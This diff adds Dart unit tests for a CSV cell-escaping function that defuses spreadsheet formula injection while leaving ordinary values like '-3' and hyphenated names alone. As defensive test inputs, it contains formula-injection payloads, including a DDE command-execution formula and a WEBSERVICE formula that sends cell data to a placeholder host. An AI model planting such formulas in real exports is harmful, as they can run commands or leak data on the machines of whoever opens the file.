@@ -47,6 +47,31 @@ void main() {
       expect(csvCell(3), '3');
     });
 
+    test('defuses cells a spreadsheet would run as a formula', () {
+      // The payloads: each would execute or fetch on open, not just display.
+      expect(csvCell('=1+1'), "'=1+1");
+      // Single quotes are not CSV-special, so this one needs no surrounding quotes.
+      expect(csvCell("=cmd|'/c calc'!A1"), "'=cmd|'/c calc'!A1");
+      expect(csvCell('=WEBSERVICE("http://x/?"&A1)'), '"\'=WEBSERVICE(""http://x/?""&A1)"');
+      expect(csvCell('@SUM(1+9)*cmd'), "'@SUM(1+9)*cmd");
+      expect(csvCell('+1+1'), "'+1+1");
+      expect(csvCell('-2+3+cmd'), "'-2+3+cmd");
+      // Leading whitespace is stripped before the sheet decides, so it hides nothing.
+      expect(csvCell('\t=1+1'), "'\t=1+1");
+    });
+
+    test('leaves values that only look dangerous alone', () {
+      // Signed numbers are values. Units and grades must not gain an apostrophe.
+      expect(csvCell('-3'), '-3');
+      expect(csvCell('+1.5'), '+1.5');
+      expect(csvCell(-3), '-3');
+      expect(csvCell(1.5), '1.5');
+      // A lone dash is the "nothing here" placeholder in two reports.
+      expect(csvCell('-'), '-');
+      // A real name is untouched, even a hyphenated one.
+      expect(csvCell('Dela Cruz-Peña, Ana'), '"Dela Cruz-Peña, Ana"');
+    });
+
     test('starts with a UTF-8 BOM and keeps accents', () {
       final bytes = buildCsv(['Name', 'Units'], [
         ['Peña, Ana', 3]
